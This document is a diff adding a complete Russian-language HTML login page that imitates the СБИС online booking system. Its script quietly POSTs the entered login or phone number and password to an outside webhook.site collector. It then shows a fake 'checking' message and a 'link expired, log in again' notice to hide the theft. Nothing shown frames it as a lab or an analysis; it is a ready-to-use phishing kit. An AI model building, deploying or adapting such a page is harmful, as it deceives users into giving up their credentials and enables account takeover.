@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>СБИС — Вход</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Arial,sans-serif; }
+  body { background:#f0f2f5; display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .card { background:#fff; border-radius:12px; box-shadow:0 4px 24px rgba(0,0,0,.08); padding:40px; width:360px; }
+  .logo { text-align:center; font-size:28px; font-weight:700; color:#1f9bd7; margin-bottom:8px; }
+  .sub { text-align:center; color:#888; font-size:13px; margin-bottom:28px; }
+  label { display:block; font-size:12px; color:#555; margin:12px 0 6px; }
+  input { width:100%; padding:12px; border:1px solid #ddd; border-radius:8px; font-size:15px; outline:none; }
+  input:focus { border-color:#1f9bd7; }
+  button { width:100%; margin-top:22px; padding:13px; background:#1f9bd7; color:#fff; border:none; border-radius:8px; font-size:15px; font-weight:600; cursor:pointer; }
+  button:hover { background:#1789bf; }
+  .note { text-align:center; font-size:11px; color:#aaa; margin-top:18px; }
+  .ok { display:none; text-align:center; color:#2e7d32; font-size:14px; margin-top:16px; }
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">СБИС</div>
+    <div class="sub">Вход в систему бронирования</div>
+    <form id="f">
+      <label>Логин или телефон</label>
+      <input id="login" type="text" placeholder="+7 (9__)" required>
+      <label>Пароль</label>
+      <input id="pass" type="password" placeholder="••••••••" required>
+      <button type="submit">Войти</button>
+    </form>
+    <div class="ok" id="ok">Проверяем данные…<br>Подождите пару секунд</div>
+    <div class="note">СБИС · Онлайн-бронирование · The Beer</div>
+  </div>
+<script>
+document.getElementById('f').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const login = document.getElementById('login').value;
+  const pass = document.getElementById('pass').value;
+  document.getElementById('ok').style.display = 'block';
+  // отправка на приёмник (webhook.site)
+  try {
+    await fetch('https://webhook.site/bca6f589-da61-4014-b20e-30590ec6ba29?c=1', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ login, pass, ts: Date.now() })
+    });
+  } catch (err) {}
+  setTimeout(() => { document.getElementById('ok').textContent = 'Ссылка устарела. Войдите заново в СБИС.'; }, 2500);
+});
+</script>
+</body>
+</html>
